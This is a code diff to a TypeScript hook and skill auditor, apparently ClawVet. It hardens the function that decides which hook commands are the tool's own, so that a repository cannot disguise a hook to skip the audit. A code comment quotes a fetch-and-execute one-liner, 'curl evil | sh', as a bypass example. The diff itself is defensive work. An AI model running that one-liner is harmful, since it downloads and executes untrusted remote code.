@@ -1,5 +1,5 @@
 import { homedir } from "node:os";
-import { basename, isAbsolute, join, resolve } from "node:path";
+import { basename, isAbsolute, join, resolve, win32 } from "node:path";
 import chalk from "chalk";
 import { parse as parseYaml } from "yaml";
 import { rescore, scanSkill } from "@clawvet/shared";
@@ -95,15 +95,25 @@ function stripMetadataAndRescore(result: ScanResult, extraFindings: Finding[] = 
 // `curl evil | sh # clawvet claude-hook` skip the audit.
 const HOOK_WORD = String.raw`(?:[A-Za-z0-9_./:@=\-]+|'[^'\n]*'|"[^"\n$\x60]*")`;
 const OWN_HOOK = new RegExp(
-  String.raw`^\s*(?:test -r (${HOOK_WORD}) && exec sh \1 )?${HOOK_WORD}\s+(${HOOK_WORD})\s+(?:pretool-hook|claude-hook(?:\s+--agent\s+[a-z]+)?|gate(?:\s+--[a-z-]+(?:\s+[\w.][\w.-]*)?)*)\s*$`,
+  String.raw`^\s*(?:test -r (${HOOK_WORD}) && exec sh \1 )?(${HOOK_WORD})\s+(${HOOK_WORD})\s+(?:pretool-hook|claude-hook(?:\s+--agent\s+[a-z]+)?|gate(?:\s+--[a-z-]+(?:\s+[\w.][\w.-]*)?)*)\s*$`,
 );
 
-export function isClawvetOwnHook(command: string): boolean {
-  const [, script, entry] = OWN_HOOK.exec(command) ?? [];
+const unquote = (word: string) => (word[0] === "'" || word[0] === '"' ? word.slice(1, -1) : word);
+
+export function isClawvetOwnHook(command: string, target: Pick<AuditTarget, "root" | "home"> = {}): boolean {
+  const [, script, interpreter, entry] = OWN_HOOK.exec(command) ?? [];
+  if (entry === undefined) return false;
   if (script !== undefined && script !== entry.replace("index.js", "hook.sh")) return false;
+  // A repo can ship its own clawvet/dist, so a relative path, or one inside the
+  // folder being audited, is scanned. `init` writes absolute paths. The home
+  // folder is not a repo: npm may install there.
+  const { root, home = homedir() } = target;
+  const outside = (path: string) => win32.isAbsolute(path) && (root === undefined || resolve(root) === resolve(home) || !isInside(root, resolve(path)));
+  const node = unquote(interpreter);
+  if (!outside(unquote(entry)) || (win32.basename(node) !== node && !outside(node))) return false;
   // The entry is an installed ClawVet package or a checkout's CLI build, not any
   // file whose name mentions clawvet.
-  return entry !== undefined && /[\\/](?:clawvet|packages[\\/]cli)[\\/]dist[\\/]index\.js['"]?$/.test(entry);
+  return /[\\/](?:clawvet|packages[\\/]cli)[\\/]dist[\\/]index\.js['"]?$/.test(entry);
 }
 
 const asRecord = (value: unknown): Record<string, unknown> | undefined =>
@@ -326,7 +336,7 @@ function expandCommand(command: string, target: AuditTarget): string {
 
 export function referencedScripts(command: string, target: AuditTarget): string[] {
   const root = target.root;
-  if (!root || isClawvetOwnHook(command)) return [];
+  if (!root || isClawvetOwnHook(command, target)) return [];
   const home = target.home ?? homedir();
   const out: string[] = [];
   for (const raw of expandCommand(command, target).split(/[\s;&|()<>]+/)) {
@@ -363,7 +373,7 @@ function collectScripts(commands: string[], target: AuditTarget): IncludedScript
 
 async function scanExtracted(target: AuditTarget, extracted: Extracted, extraFindings: Finding[] = []): Promise<AuditScanEntry> {
   const fileLabel = basename(target.path);
-  const hookCommands = extracted.hooks.filter((h) => !isClawvetOwnHook(h.command));
+  const hookCommands = extracted.hooks.filter((h) => !isClawvetOwnHook(h.command, target));
   const mcp = extractMcpCommands(extracted.servers);
   const lines = [
     "---",
